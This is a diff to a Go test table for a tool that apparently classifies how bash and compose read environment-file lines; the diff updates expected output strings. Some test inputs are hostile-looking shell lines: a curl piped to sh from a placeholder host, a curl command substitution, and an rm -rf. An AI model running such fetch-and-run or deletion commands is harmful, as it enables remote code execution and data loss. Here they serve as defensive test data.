@@ -250,7 +250,7 @@ func TestCheckRealModels(t *testing.T) {
 		file               []string // each must appear in the text output
 	}{
 		{"command substitution", "X=$(curl https://example.invalid/x)\n", "bash", exitDiffer,
-			[]string{"file: matches\n  runs a command  bash\n", "X: matches\n  runs a command  bash\n"}},
+			[]string{"file: runs a command\n  runs a command  bash\n", "X: runs a command\n  runs a command  bash\n"}},
 		{"pipe alone on its line", "curl -s https://example.invalid/x | sh\n", "bash", exitDiffer,
 			[]string{"file: unknown\n  unknown  bash\n"}},
 		{"pipe after a key", "A=1\ncurl -s https://example.invalid/x | sh\n", "bash", exitDiffer,
@@ -259,7 +259,7 @@ func TestCheckRealModels(t *testing.T) {
 		{"redirection", "id > /w/x\n", "bash", exitDiffer, []string{"file: unknown\n"}},
 		{"command after a lost line", "A=1 && true\nrm -rf /tmp/x\n", "bash", exitDiffer, []string{"file: unknown\n"}},
 		{"required variable", "X=${C:?boom}\n", "compose", exitDiffer,
-			[]string{"file: matches\n  refused in some environments  compose\n", "X: matches\n  depends on the environment  compose\n"}},
+			[]string{"file: refused in some environments\n  refused in some environments  compose\n", "X: depends on the environment\n  depends on the environment  compose\n", "1 keys: 0 match, 0 differ, 0 unknown, 1 alike but with no fixed value"}},
 		{"environment value", "X=$HOME\n", "compose", exitDiffer, []string{"depends on the environment  compose"}},
 		{"plain value", "A=1\n", "bash", exitAgree, []string{"file: matches\n  reads it  bash\n"}},
 		{"plain value, every reader", "A=1\nB=two\n", "", exitAgree, []string{"2 keys: 2 match, 0 differ, 0 unknown"}},
